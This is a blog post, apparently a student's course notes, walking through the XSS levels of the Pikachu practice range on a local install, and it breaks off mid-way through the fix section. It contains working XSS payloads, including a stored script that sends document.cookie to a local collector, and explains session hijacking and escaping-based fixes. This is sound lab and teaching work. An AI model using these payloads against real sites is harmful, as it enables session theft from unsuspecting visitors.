@@ -1,0 +1,451 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Pikachu 靶场 XSS 三关：从弹窗到把 cookie 偷走 | waterwater-blue</title><meta name="author" content="waterwater-blue"><meta name="copyright" content="waterwater-blue"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="fff7fa"><meta name="description" content="环境还是本地 phpstudy 搭的那套，入口 http:&#x2F;&#x2F;127.0.0.1&#x2F;pikachu。SQL 注入那六关打完，接着往下走 XSS 模块。 这篇按我实际打的顺序写：反射型 get、反射型 post、存储型、DOM 型。中间 pkxss 后台坏了大半个小时，那个坑单独放在第五节，估计不少人会栽在同一个地方。 一开始我以为 XSS 就是让页面弹个框，打完才发现弹框只是”证明我进来了”，真正的">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Pikachu 靶场 XSS 三关：从弹窗到把 cookie 偷走">
+<meta property="og:url" content="https://waterwater-blue.github.io/2026/12/05/pikachu-xss-writeup/index.html">
+<meta property="og:site_name" content="waterwater-blue">
+<meta property="og:description" content="环境还是本地 phpstudy 搭的那套，入口 http:&#x2F;&#x2F;127.0.0.1&#x2F;pikachu。SQL 注入那六关打完，接着往下走 XSS 模块。 这篇按我实际打的顺序写：反射型 get、反射型 post、存储型、DOM 型。中间 pkxss 后台坏了大半个小时，那个坑单独放在第五节，估计不少人会栽在同一个地方。 一开始我以为 XSS 就是让页面弹个框，打完才发现弹框只是”证明我进来了”，真正的">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://waterwater-blue.github.io/img/butterfly-icon.png">
+<meta property="article:published_time" content="2026-12-05T10:00:00.000Z">
+<meta property="article:modified_time" content="2026-12-05T10:11:03.889Z">
+<meta property="article:author" content="waterwater-blue">
+<meta property="article:tag" content="Pikachu">
+<meta property="article:tag" content="XSS">
+<meta property="article:tag" content="渗透测试">
+<meta property="article:tag" content="网络安全">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://waterwater-blue.github.io/img/butterfly-icon.png"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "Pikachu 靶场 XSS 三关：从弹窗到把 cookie 偷走",
+  "url": "https://waterwater-blue.github.io/2026/12/05/pikachu-xss-writeup/",
+  "image": "https://waterwater-blue.github.io/img/butterfly-icon.png",
+  "datePublished": "2026-12-05T10:00:00.000Z",
+  "dateModified": "2026-12-05T10:11:03.889Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "waterwater-blue",
+      "url": "https://waterwater-blue.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.ico"><link rel="canonical" href="https://waterwater-blue.github.io/2026/12/05/pikachu-xss-writeup/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.0"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        const data = { value }
+
+        if (ttl != null) {
+          data.expiry = Date.now() + ttl * 86400000
+        }
+
+        localStorage.setItem(key, JSON.stringify(data))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', 'fff7fa')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'Pikachu 靶场 XSS 三关：从弹窗到把 cookie 偷走',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><meta name="generator" content="Hexo 8.1.2"></head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/butterfly-icon.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">7</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">14</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">3</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">waterwater-blue</span></a><a class="nav-page-title" href="/"><span class="site-name">Pikachu 靶场 XSS 三关：从弹窗到把 cookie 偷走</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">Pikachu 靶场 XSS 三关：从弹窗到把 cookie 偷走</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-05T10:00:00.000Z" title="发表于 2026-12-05 18:00:00">2026-12-05</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-05T10:11:03.889Z" title="更新于 2026-12-05 18:11:03">2026-12-05</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/%E8%AF%BE%E7%A8%8B%E7%AC%94%E8%AE%B0/">课程笔记</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><p>环境还是本地 phpstudy 搭的那套，入口 <code>http://127.0.0.1/pikachu</code>。SQL 注入那六关打完，接着往下走 XSS 模块。</p>
+<p>这篇按我实际打的顺序写：反射型 get、反射型 post、存储型、DOM 型。中间 pkxss 后台坏了大半个小时，那个坑单独放在第五节，估计不少人会栽在同一个地方。</p>
+<p>一开始我以为 XSS 就是让页面弹个框，打完才发现弹框只是”证明我进来了”，真正的后果在后面——一条留言能把每个访问者的登录凭据抄走。</p>
+<hr>
+<h2 id="一、反射型-XSS（get）：先搞清楚输入去了哪儿"><a href="#一、反射型-XSS（get）：先搞清楚输入去了哪儿" class="headerlink" title="一、反射型 XSS（get）：先搞清楚输入去了哪儿"></a>一、反射型 XSS（get）：先搞清楚输入去了哪儿</h2><p>这一关的页面很朴素，一个输入框加一个 submit：</p>
+<blockquote>
+<p>Which NBA player do you like?</p>
+</blockquote>
+<p>我第一次没急着上 payload，先输了 <code>kobe</code>，点提交。</p>
+<p><img src="/img/pikachu-xss/refl-get-01.png"></p>
+<p>页面回了一句话：”愿你和kobe一样，永远年轻，永远热血沸腾！”，下面还配了张科比的照片。</p>
+<p>这一步看起来像废话，其实是整关的重点：<strong>它证明了我输进去的东西，会被原样塞进页面的 HTML 里</strong>。既然我的字能进页面，那我要做的只是让这些字变成标签。</p>
+<p>顺手按 F12 看了下源码：</p>
+<p><img src="/img/pikachu-xss/refl-get-02.png"></p>
+<p>输出点在这儿：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">p</span> <span class="attr">class</span>=<span class="string">&#x27;notice&#x27;</span>&gt;</span>who is &#123;$_GET[&#x27;message&#x27;]&#125;, I don&#x27;t care!<span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>输入框那行的属性是：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">input</span> <span class="attr">class</span>=<span class="string">&quot;xss_in&quot;</span> <span class="attr">type</span>=<span class="string">&quot;text&quot;</span> <span class="attr">maxlength</span>=<span class="string">&quot;100&quot;</span> <span class="attr">name</span>=<span class="string">&quot;message&quot;</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p><code>maxlength=&quot;100&quot;</code> 是前端加的长度限制。这个东西只管住”手打”这一条路，管不住改地址栏，也不用管，因为我们接下来要发的 payload 才 31 个字符。</p>
+<p>把输入换成：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">script</span>&gt;</span><span class="language-javascript"><span class="title function_">alert</span>(<span class="string">&#x27;xss&#x27;</span>)</span><span class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>点 submit，弹窗出来了。</p>
+<p><img src="/img/pikachu-xss/refl-get-03.png"></p>
+<p>地址栏也跟着变了：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1/pikachu/vul/xss/xss_reflected_get.php?message=&lt;script&gt;alert(%27xss%27)&lt;/script&gt;&amp;submit=submit</span><br></pre></td></tr></table></figure>
+
+<p>浏览器把单引号编码成了 <code>%27</code>，其他字符没动。这也说明它是 GET：<strong>payload 全程躺在 URL 里，服务器收到、回显、再原样吐回来</strong>。</p>
+<p>服务器根本不知道自己在输出一段脚本。它以为自己只是在拼一句话。</p>
+<hr>
+<h2 id="二、反射型-XSS（post）：同一个洞，换个入口"><a href="#二、反射型-XSS（post）：同一个洞，换个入口" class="headerlink" title="二、反射型 XSS（post）：同一个洞，换个入口"></a>二、反射型 XSS（post）：同一个洞，换个入口</h2><p>第二关页面长得一模一样，但表单的 <code>method</code> 改成了 <code>post</code>。</p>
+<p><img src="/img/pikachu-xss/refl-post-01.png"></p>
+<p>同样的 payload 填进去，点 submit，一样弹。</p>
+<p><img src="/img/pikachu-xss/refl-post-02.png"></p>
+<p>唯一的区别在地址栏：<strong>它一点变化都没有</strong>。</p>
+<p>因为 POST 的参数不放在 URL 里，而是塞在 HTTP 请求体里。你在地址栏看到的永远是 <code>xss_reflected_post.php</code>，payload 藏在你眼睛看不到的地方。</p>
+<p>这一关单独列出来是有道理的。它说明两件事：</p>
+<ol>
+<li>漏洞和”参数是 GET 还是 POST”没关系，只要你的输入会被原样输出，两种都能打</li>
+<li>“URL 看起来很干净”不等于安全，<code>F12 → Network</code> 里点开那个请求，<code>Form Data</code> 一行就是 payload</li>
+</ol>
+<p>之前打 SQL 注入的时候也吃过类似的教训——数字型那关以为 GET 才有注入，其实 POST 一样，只是参数换了地方放。</p>
+<hr>
+<h2 id="三、把-alert-换成真东西"><a href="#三、把-alert-换成真东西" class="headerlink" title="三、把 alert 换成真东西"></a>三、把 <code>alert</code> 换成真东西</h2><p>弹框只能说明”代码被执行了”，这句话对老师没法交代。真要说明问题，得让页面自己把登录凭据交出来。</p>
+<p>我把 payload 换成：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">script</span>&gt;</span><span class="language-javascript"><span class="title function_">alert</span>(<span class="variable language_">document</span>.<span class="property">cookie</span>)</span><span class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>结果是这样：</p>
+<p><img src="/img/pikachu-xss/refl-get-04.png"></p>
+<p>弹窗里十六个字符：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">PHPSESSID=bao2hacukgmn08782dgqeqfm14</span><br></pre></td></tr></table></figure>
+
+<p>这串东西就是 cookie。它的作用是让服务器认识你。</p>
+<p>HTTP 协议本身不记人。你发一个请求，服务器处理完就忘了，下一个请求它不知道是不是同一个人。所以第一次见面，服务器给你发一张写着编号的条子：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">PHPSESSID = bao2hacukgmn08782dgqeqfm14</span><br></pre></td></tr></table></figure>
+
+<p>浏览器替你收着这张条子（存在 cookie 里），此后每次访问这个站，浏览器自动把条子递过去。服务器拿编号去自己的本子上查：<code>bao2hac... → 已登录用户</code>，然后放行。</p>
+<p><strong>它只认条子上的编号，不认人。</strong></p>
+<p>所以谁拿到这个编号，谁就能换成别人的身份，全程不需要知道密码。这就是 XSS 最经典的用法——会话劫持。</p>
+<p>顺便说一句，<code>alert(document.cookie)</code> 这行我一开始是往输入框里敲的，输入框窄，敲到后面只能看见尾巴：</p>
+<p><img src="/img/pikachu-xss/refl-get-05.png"></p>
+<p>看着像没输全，其实内容在。这种”看起来不对”的时候最容易被自己骗，白折腾半天。后来改成直接编辑地址栏参数，一眼就能看全。</p>
+<hr>
+<h2 id="四、存储型-XSS：一条留言，等着所有人"><a href="#四、存储型-XSS：一条留言，等着所有人" class="headerlink" title="四、存储型 XSS：一条留言，等着所有人"></a>四、存储型 XSS：一条留言，等着所有人</h2><p>这一关是个留言板，一个 textarea 加 submit。跟反射型最大的不同是——<strong>它会把你的留言存进数据库</strong>。</p>
+<p>先看页面长什么样：</p>
+<p><img src="/img/pikachu-xss/stored-01.png"></p>
+<p>我填的不是弹框，而是偷 cookie 的脚本：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">script</span>&gt;</span><span class="language-javascript"><span class="keyword">new</span> <span class="title class_">Image</span>().<span class="property">src</span>=<span class="string">&#x27;http://127.0.0.1/pikachu/pkxss/xcookie/cookie.php?cookie=&#x27;</span>+<span class="variable language_">document</span>.<span class="property">cookie</span></span><span class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>拆开看就三块：</p>
+<ul>
+<li><code>document.cookie</code> 把你浏览器里的 cookie 读出来</li>
+<li>拼成一个网址，cookie 挂在 <code>?cookie=</code> 后面</li>
+<li><code>new Image().src = ...</code> 让浏览器去加载这张”图片”</li>
+</ul>
+<p>最后这一步是关键。浏览器对图片请求基本不管跨域，只要 <code>src</code> 写了地址就会去请求。所以数据能发出去，而且：</p>
+<ul>
+<li>页面不会跳转，受害者毫无感觉</li>
+<li>不写 <code>&lt;script src=...&gt;</code>，不用等外部脚本加载</li>
+<li>收到响应当垃圾丢掉就行，反正也不需要读回来</li>
+</ul>
+<p>为什么不用 <code>location.href</code>？那会让整个页面跳走，人一眼就发现。用 <code>new Image()</code> 悄悄发完，页面原样还在。</p>
+<p>提交之后，留言列表变成这样：</p>
+<p><img src="/img/pikachu-xss/stored-02.png"></p>
+<p><strong>多了两条。</strong> 上面一条是我之前测试用的 <code>1</code>，下面一条只有”删除”两个字，正文是空的。</p>
+<p>空不代表没存进去。存进去的是 <code>&lt;script&gt;...&lt;/script&gt;</code>，浏览器渲染页面时把标签当代码执行了，不会把标签本身显示出来。所以”看不见内容”恰恰是它生效的样子。</p>
+<p>然后去 pkxss 后台看有没有收到东西：</p>
+<p><img src="/img/pikachu-xss/stored-03.png"></p>
+<p>收到了。<code>cookie</code> 那列就是我的 <code>PHPSESSID</code>，<code>referer</code> 显示是从 <code>xss_stored.php</code> 发出来的，<code>useragent</code> 是我的 Chrome。</p>
+<p>这三个字段基本就是攻击者要的全部信息：偷到了什么、从哪儿偷的、受害者是谁。</p>
+<p>更值得记一笔的是：<strong>这条记录不是我重新提交出来的</strong>。我后来什么也没做，只是又打开了一次留言板页面，后台就多了一条。因为 payload 躺在数据库里，页面每次渲染，浏览器就执行一次，就再发一次请求。</p>
+<p>这就是存储型和反射型最本质的差别。反射型要骗人点链接，点完就没了；存储型提交一次，之后<strong>每个访问这个页面的人都在替你重新发起一次攻击</strong>，包括管理员。</p>
+<hr>
+<h2 id="五、中间坏掉的那个后台"><a href="#五、中间坏掉的那个后台" class="headerlink" title="五、中间坏掉的那个后台"></a>五、中间坏掉的那个后台</h2><p>这一段是纯踩坑，但挺值得写，因为我卡了很久。</p>
+<p>按套路提交完留言，去 <code>pkxss/pkxss_login.php</code> 用 <code>admin / 123456</code> 登录，页面直接甩一句：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">数据库连接失败，请检查config.inc.php配置文件</span><br></pre></td></tr></table></figure>
+
+<p>第一反应是去看配置。<code>pkxss/inc/config.inc.php</code> 里写的是 <code>localhost / root / root / pkxss</code>，跟靶场主配置 <code>inc/config.inc.php</code> 只差主机名（一个 <code>localhost</code>，一个 <code>127.0.0.1</code>），密码库名都对。</p>
+<p>改了半天主机名，还是这条报错。</p>
+<p>后来才想到一个更基础的可能：<strong>这个库压根没被创建过</strong>。用 mysql 客户端一查：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">show</span> databases;</span><br></pre></td></tr></table></figure>
+
+<p>结果只有 <code>pikachu</code>，没有 <code>pkxss</code>。</p>
+<p>Pikachu 主程序装的时候会建 <code>pikachu</code> 库，但 <code>pkxss</code> 是独立的一套，得单独初始化。目录里那个 <code>pkxss_install.php</code> 就是干这个的，它建四张表：</p>
+<table>
+<thead>
+<tr>
+<th>表</th>
+<th>用途</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>users</code></td>
+<td>后台账号</td>
+</tr>
+<tr>
+<td><code>cookies</code></td>
+<td>偷到的 cookie</td>
+</tr>
+<tr>
+<td><code>fish</code></td>
+<td>钓鱼页拿到的账号密码</td>
+</tr>
+<tr>
+<td><code>keypress</code></td>
+<td>键盘记录</td>
+</tr>
+</tbody></table>
+<p>访问 <code>http://127.0.0.1/pikachu/pkxss/pkxss_install.php</code>，点一下”安装&#x2F;初始化”就建好了。我图省事直接手工建的，四张表的 SQL 都在那个文件里，照抄就行。</p>
+<p><strong>这个坑还有一个连带后果：之前提交的那条 payload 白打了。</strong> 因为 <code>cookie.php</code> 一开头就 <code>connect()</code>，连不上库直接 <code>exit</code>，请求到了也存不下来。所以后台修好之后，得回去把留言板页面刷新一次，让浏览器重新执行一遍脚本。</p>
+<p>现在回头看，那句报错其实说得很清楚——“配置”两个字把我带偏了，我一直在检查用户名密码，没想过是库不存在。</p>
+<hr>
+<h2 id="六、DOM-型-XSS：服务器全程没看见"><a href="#六、DOM-型-XSS：服务器全程没看见" class="headerlink" title="六、DOM 型 XSS：服务器全程没看见"></a>六、DOM 型 XSS：服务器全程没看见</h2><p>这一关页面最简单，一个输入框一个按钮，点下去下面出现一行字：</p>
+<blockquote>
+<p>what do you see?</p>
+</blockquote>
+<p>先按前面的习惯，输 <code>abc</code>，点 “click me!”：</p>
+<p><img src="/img/pikachu-xss/dom-02.png"></p>
+<p>冒出来一个蓝色链接。我手贱点了一下，跳到了 404：</p>
+<p><img src="/img/pikachu-xss/dom-01.png"></p>
+<p>注意地址栏：<code>/pikachu/vul/xss/abc</code>。</p>
+<p>这就是答案——我输入的 <code>abc</code> 被拼成了一个链接的地址。既然地址是我控制的，那就能闭合它。</p>
+<p>源码只有几行：</p>
+<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">function</span> <span class="title function_">domxss</span>(<span class="params"></span>)&#123;</span><br><span class="line">    <span class="keyword">var</span> str = <span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&quot;text&quot;</span>).<span class="property">value</span>;</span><br><span class="line">    <span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&quot;dom&quot;</span>).<span class="property">innerHTML</span> = <span class="string">&quot;&lt;a href=&#x27;&quot;</span>+str+<span class="string">&quot;&#x27;&gt;what do you see?&lt;/a&gt;&quot;</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><code>str</code> 被塞进 <code>href=&#39;...&#39;</code> 的单引号里。所以先要一个 <code>&#39;</code> 把属性闭合，再用 <code>&gt;</code> 把 <code>&lt;a&gt;</code> 标签闭合，然后随便写自己的标签：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&#x27;&gt;<span class="tag">&lt;<span class="name">img</span> <span class="attr">src</span>=<span class="string">x</span> <span class="attr">onerror</span>=<span class="string">alert(1)</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>点 “click me!”，立刻弹：</p>
+<p><img src="/img/pikachu-xss/dom-03.png"></p>
+<p>这次不用点那个链接。<code>src=x</code> 是个不存在的图，加载失败自动触发 <code>onerror</code>，弹窗就出来了。</p>
+<p><strong>然后看地址栏，它还是干净的 <code>xss_dom.php</code>。</strong></p>
+<p>再开 F12 的 Network 面板刷新，也找不到任何带 payload 的请求。因为这段拼接完全发生在浏览器里：服务器发来的 HTML 中，输入框写的是 <code>value=&quot;&quot;</code>，是页面自己的 JS 把框里的值读出来、拼成标签、写进 <code>innerHTML</code>。</p>
+<p>服务器不知道我输入了什么，也不知道页面上多了一个 <code>&lt;img&gt;</code>。</p>
+<p>这也是这一关和其他两关最根本的区别。反射型是服务器把我发的东西拼进响应，它全程知情，日志里有；存储型是服务器把东西存进库再吐出来，日志和数据库都有；DOM 型是服务器只送了个空壳，剩下的活它没参与，<strong>WAF、访问日志、代码审计全查不到</strong>。</p>
+<p>对攻击者来说，这一点的价值比”能弹框”大得多：它是服务端防御体系的结构性盲区。现在前端框架满天飞，数据从接口拿回来往 <code>innerHTML</code> 或者 <code>v-html</code> 里一塞，就是这种洞。</p>
+<p>顺带说一句，这一关的 payload 只能自己手打，没法做成链接发给别人，因为它从输入框取值。真实的 DOM 型大多是从 <code>location.hash</code> 取值，那时候就能发链接了——<code>#</code> 后面的内容浏览器不会发给服务器，所以照样没有痕迹。</p>
+<hr>
+<h2 id="七、三种放一起看"><a href="#七、三种放一起看" class="headerlink" title="七、三种放一起看"></a>七、三种放一起看</h2><table>
+<thead>
+<tr>
+<th></th>
+<th>反射型</th>
+<th>存储型</th>
+<th>DOM 型</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>payload 在哪儿</td>
+<td>URL 或请求体</td>
+<td>数据库</td>
+<td>浏览器内存</td>
+</tr>
+<tr>
+<td>HTML 谁拼的</td>
+<td>服务器 PHP</td>
+<td>服务器 PHP</td>
+<td>浏览器 JS</td>
+</tr>
+<tr>
+<td>服务器见过 payload 吗</td>
+<td>见过</td>
+<td>见过，还存了</td>
+<td>完全没见过</td>
+</tr>
+<tr>
+<td>触发方式</td>
+<td>骗人点链接</td>
+<td>谁访问谁中招</td>
+<td>骗人点链接</td>
+</tr>
+<tr>
+<td>影响面</td>
+<td>一人一次</td>
+<td>所有访问者，持续</td>
+<td>一人一次</td>
+</tr>
+<tr>
+<td>日志&#x2F;WAF 痕迹</td>
+<td>有</td>
+<td>有</td>
+<td>无</td>
+</tr>
+<tr>
+<td>修在哪儿</td>
+<td>服务端输出点</td>
+<td>服务端输出点</td>
+<td>前端 JS</td>
+</tr>
+</tbody></table>
+<p>三个关系记这三句就够了：</p>
+<p><strong>反射和存储差的是”存不存”。</strong> 病根一样，都是输入被原样输出到 HTML。存储型多做一件事：把输出结果存下来，让后来的人替你反复触发。所以存储型等于一次会自动重放的反射型。</p>
+<p><strong>DOM 和前两个差的是”谁拼”。</strong> 前两个的 HTML 是服务器拼好送来的，浏览器照着渲染；DOM 型是浏览器自己拼。所以服务端那套防御对它全无效。</p>
+<p><strong>隐蔽性是递增的。</strong> 反射型的 payload 明晃晃躺在 URL 里，存储型至少在数据库留了记录，DOM 型在服务器上什么都查不到。</p>
+<p>再往上抽象一层，XSS 和 SQL 注入其实是同一个错误的两种表现：<strong>数据和代码的边界没划清</strong>。SQL 注入是被 MySQL 解析器把输入当成了语句，XSS 是被 HTML 解析器把输入当成了标签。所以防护思路也一样——让数据永远只是数据。</p>
+<hr>
+<h2 id="八、怎么修"><a href="#八、怎么修" class="headerlink" title="八、怎么修"></a>八、怎么修</h2><p>反射型、存储型是同一个改法，在输出点转义：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">echo</span> <span class="title function_ invoke__">htmlspecialchars</span>(<span class="variable">$message</span>, ENT_QUOTES, <span class="string">&#x27;UTF-8&#x27;</span>);</span><br></pre></td></tr></table></figure>
+
+<p><code>&lt;</code> 变 <code>&amp;lt;</code>，<code>&gt;</code> 变 <code>&amp;gt;</code>，浏览器看到的就是一串普通文字，不会当标签解析。</p>
+<p>注意是<strong>输出时转义</strong>，不是入库前过滤。入库前过滤的坏处是数据被永久改坏了，导出到别的地方（比如客户端、报表）就带着实体编码，而输出转义只在需要的地方生效。存储型也不例外，虽然它在库里躺了一段，但真正危险的是被 <code>echo</code> 出来的那一刻。</p>
+<p>DOM 型，上面这行没有任何用。因为它要转义的字符串根本没经过服务器。</p>
+<p>这一关只能改前端：</p>
